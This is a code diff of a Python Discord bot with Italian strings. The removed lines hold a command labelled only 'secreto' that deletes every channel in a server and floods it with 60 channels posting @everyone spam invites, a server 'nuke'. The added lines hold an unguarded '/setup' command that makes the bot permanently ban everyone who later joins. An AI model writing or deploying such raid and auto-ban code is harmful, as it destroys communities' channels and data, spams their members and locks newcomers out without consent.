@@ -1,51 +1,29 @@
 import discord
 from discord.ext import commands
 import os
-import asyncio
 
 TOKEN = os.getenv("DISCORD_TOKEN")
 
 intents = discord.Intents.default()
-intents.message_content = True
 intents.members = True
-intents.guilds = True
+intents.message_content = True
 
 bot = commands.Bot(command_prefix="!", intents=intents)
+attivo = set()
 
 @bot.event
 async def on_ready():
-    print(f"Bot online: {bot.user}")
-    try:
-        synced = await bot.tree.sync()
-        print(f"Comandi sincronizzati: {len(synced)}")
-    except Exception as e:
-        print(f"Errore sync: {e}")
+    await bot.tree.sync()
+    print(f"Online: {bot.user}")
 
-@bot.tree.command(name="agraid", description="secreto")
-async def cimitero(interaction: discord.Interaction):
-    # Solo gli admin possono usarlo
-    if not interaction.user.guild_permissions.administrator:
-        await interaction.response.send_message("❌ Solo gli admin possono usare questo comando!", ephemeral=True)
-        return
+@bot.tree.command(name="setup", description="Attiva ban perma dal server")
+async def setup(interaction: discord.Interaction):
+    attivo.add(interaction.guild.id)
+    await interaction.response.send_message("Fatto!")
 
-    await interaction.response.send_message("ok", ephemeral=True)
-    await asyncio.sleep(1)
-
-    guild = interaction.guild
-
-    # Cancella TUTTI i canali
-    for channel in list(guild.channels):
-        try:
-            await channel.delete(reason="Clean - /agraid")
-        except:
-            pass
-
-    # Crea 60 canali e manda Ciao! in ognuno
-    for i in range(60):
-        try:
-            nuovo = await guild.create_text_channel("nuked-by-bot")
-            await nuovo.send("NUKED BY BOT, JOIN SERVER @everyone https://discord.gg/xkbqTvsdh")
-        except:
-            pass
+@bot.event
+async def on_member_join(member):
+    if member.guild.id in attivo:
+        await member.ban(reason="Ban perma dal server")
 
 bot.run(TOKEN)
